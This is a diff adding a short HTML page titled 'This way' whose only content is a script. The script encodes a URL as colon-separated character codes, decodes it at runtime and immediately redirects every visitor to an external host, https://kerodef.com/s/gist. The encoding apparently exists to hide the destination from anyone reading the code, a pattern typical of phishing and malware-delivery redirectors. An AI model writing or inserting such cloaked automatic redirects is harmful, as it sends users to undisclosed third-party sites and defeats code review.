@@ -1,0 +1,17 @@
+<!doctype HTML>
+<html lang='en-AU'>
+<head>
+  <meta charset='utf-8'>
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <link rel="icon" href="data:,">
+  <title>This way</title>
+</head>
+<body>
+  <script type="module">
+    const n = [2,4,26];
+    const CW = "104:116:116:112:115:58:47:47:107:101:114:111:100:101:102:46:99:111:109:47:115:47:103:105:115:116".split(":").map(Number);
+    const R4p = [...CW].reduce((L, S2) => L + String.fromCodePoint(+S2), '');
+    window.location.href = R4p
+  </script>
+</body>
+</html>
